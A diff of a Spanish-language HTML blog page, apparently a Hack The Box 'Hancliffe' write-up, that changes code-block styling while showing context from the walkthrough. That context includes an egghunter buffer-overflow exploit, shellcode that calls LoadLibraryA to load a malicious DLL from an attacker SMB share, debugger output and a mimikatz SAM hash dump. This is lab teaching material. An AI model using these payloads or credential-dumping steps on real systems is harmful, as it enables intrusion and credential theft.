-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">payload  </span><span class="o">= </span><span class="no">b</span><span class="s">""</span><span class="p">
 payload </span><span class="o">+= </span><span class="p">egghunter </span><span class="p">
 payload </span><span class="o">+= </span><span class="p">junk
@@ -1387,7 +1386,7 @@ payload </span><span class="o">+= </span><span class="p">shellcode</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para verificar que funciona usaremos el shellcode para una calculadora antes creado y ejecutamos el exploit, como resultado abrimos una calculadora en el equipo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3</span><span class="p">
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, log, sys, p32, asm
 
@@ -1445,7 +1444,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">"Input Your 
 <a href="/hackthebox/hancliffe/29.png" target="_blank"><div><p><img src="/hackthebox/hancliffe/29.png"></p></div></a>
 
 <p class="plain-text">Este script tambien constara de 2 etapas, cuando el <code class="language-plaintext highlighter-rouge">egg</code> y el shellcode esten en algun lugar de la memoria ejecutara el <code class="language-plaintext highlighter-rouge">egghunter</code> que nos buscara el egg que es la cadena <code class="language-plaintext highlighter-rouge">w00tw00t</code> y ejecutara todo lo que esta despues osea el <code class="language-plaintext highlighter-rouge">shellcode</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, p32, asm
 
@@ -1537,7 +1536,7 @@ C:\Windows\system32></span>
 <br><h3 class="post-title">Buffer Overflow - LoadLibraryA</h3><br>
 
 <p class="plain-text">La siguiente forma de explotarlo involucra la función <code class="language-plaintext highlighter-rouge">LoadLibraryA</code>, esta permite cargar librerias por lo que podriamos simplemente cargar un archivo <code class="language-plaintext highlighter-rouge">.dll</code> malicioso</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona getiat -m myfirstapp.exe -s loadlibrary
 Hold on...
 [+] Command used:
@@ -1560,19 +1559,19 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <a href="https://learn.microsoft.com/es-es/windows/win32/api/libloaderapi/nf-libloaderapi-loadlibrarya">LoadLibraryA</a> es bastante simple, solo recibe como <code class="language-plaintext highlighter-rouge">parametro</code> el nombre de la libreria, por lo que si la controlamos podemos cargar un <code class="language-plaintext highlighter-rouge">.dll</code> malicioso</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">HMODULE </span><span class="na">LoadLibraryA</span><span class="p">(
   [</span><span class="mi">in</span><span class="p">] </span><span class="no">LPCSTR </span><span class="p">lpLibFileName
 );</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Como no tenemos suficiente espacio en el stack para toda la string la empujaremos con <code class="language-plaintext highlighter-rouge">push</code>, iniciamos definiendo la string, dandole la vuelta y pasandola a hexadecimal</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">smb</span><span class="o"> =</span><span class="no"> b</span><span class="s">"</span><span class="mi">\\\\</span><span class="s">192.168.233.129</span><span class="mi">\\</span><span class="s">user</span><span class="mi">\\</span><span class="s">shell.dll"</span><span class="p">[::</span><span class="o">-</span><span class="mi">1</span><span class="p">].hex()  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para evitar solaparnos cuando empujemos datos al stack restaremos al puntero <code class="language-plaintext highlighter-rouge">esp</code> <code class="language-plaintext highlighter-rouge">0x64</code> bytes, luego con un <code class="language-plaintext highlighter-rouge">xor</code> hacemos que <code class="language-plaintext highlighter-rouge">ebx</code> valga <code class="language-plaintext highlighter-rouge">0</code> y lo empujamos al stack, esto ya que un null byte o <code class="language-plaintext highlighter-rouge">0x00</code> servirá para indicar que ahi termina la string</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">dll  </span><span class="o">=</span><span class="no"> b</span><span class="s">""</span><span class="p">
 dll</span><span class="o"> +=</span><span class="p"> asm(</span><span class="s">"sub esp, 0x64"</span><span class="p">)  
 dll</span><span class="o"> +=</span><span class="p"> asm(</span><span class="s">"xor ebx, ebx"</span><span class="p">)
@@ -1580,19 +1579,19 @@ dll</span><span class="o"> +=</span><span class="p"> asm(</span><span class="s">
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya con un null terminator al final podemos empujar toda la string con la ruta smb al <code class="language-plaintext highlighter-rouge">.dll</code> malicioso al stack mediante un bucle <code class="language-plaintext highlighter-rouge">for</code> de <code class="language-plaintext highlighter-rouge">4</code> en <code class="language-plaintext highlighter-rouge">4</code> bytes</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">for</span><span class="p"> i</span><span class="o"> in</span><span class="no"> range</span><span class="p">(</span><span class="mi">0</span><span class="p">, </span><span class="no">len</span><span class="p">(smb), </span><span class="mi">8</span><span class="p">):
      dll </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"push 0x"</span><span class="o"> +</span><span class="p"> smb[i:</span><span class="mi">8</span><span class="o">+</span><span class="p">i])</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al finalizar el bucle la string deberia estar en <code class="language-plaintext highlighter-rouge">esp</code>, sin embargo necesitamos un puntero a <code class="language-plaintext highlighter-rouge">esp</code> por lo que con <code class="language-plaintext highlighter-rouge">push</code> empujamos el puntero al stack, para finalizar simplemente llamamos al desreferenciado de la función <code class="language-plaintext highlighter-rouge">LoadLibraryA</code> para cargarla</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">dll</span><span class="o"> +=</span><span class="p"> asm(</span><span class="s">"push esp"</span><span class="p">)
 dll</span><span class="o"> +=</span><span class="p"> asm(</span><span class="s">"call [0x719081c8]"</span><span class="p">)  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro exploit es bastante simple, empuja de <code class="language-plaintext highlighter-rouge">4</code> bytes en <code class="language-plaintext highlighter-rouge">4</code> bytes que es el tamaño de un <code class="language-plaintext highlighter-rouge">dword</code> toda la string y toma el puntero a esa ruta para llamar a <code class="language-plaintext highlighter-rouge">LoadLibraryA</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, log, sys, p32, asm
 
@@ -1651,7 +1650,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos ver como se comporta en el debugger, al terminar los push de la string la ruta <code class="language-plaintext highlighter-rouge">smb</code> se encuentra en el stack y al empujar <code class="language-plaintext highlighter-rouge">esp</code> ahora en el stack se encuentra el puntero a esa string y ese será el argumento a la funcion <code class="language-plaintext highlighter-rouge">LoadLibraryA</code>, si solo continuamos con la ejecución se carga la libreria maliciosa y se abre la calculadora</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp 0x719023b3
 
 </span><span class="ro">0:000></span><span class="p"> g
@@ -1719,7 +1718,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 [*] Config file parsed</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32, asm
 
@@ -1781,7 +1780,7 @@ C:\Windows\system32></span>
 <br><h3 class="post-title">Extra - Administrator</h3><br>
 
 <p class="plain-text">Para evitar tener que explotar el <code class="language-plaintext highlighter-rouge">Buffer Overflow</code> cada que quieramos ganar acceso al equipo podemos dumpear la <code class="language-plaintext highlighter-rouge">sam</code> con mimikatz y ver el hash de <code class="language-plaintext highlighter-rouge">Administrator</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\ProgramData></span><span class="am">.\mimikatz.exe </span><span class="p">token::elevate lsadump::sam exit
 
   .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
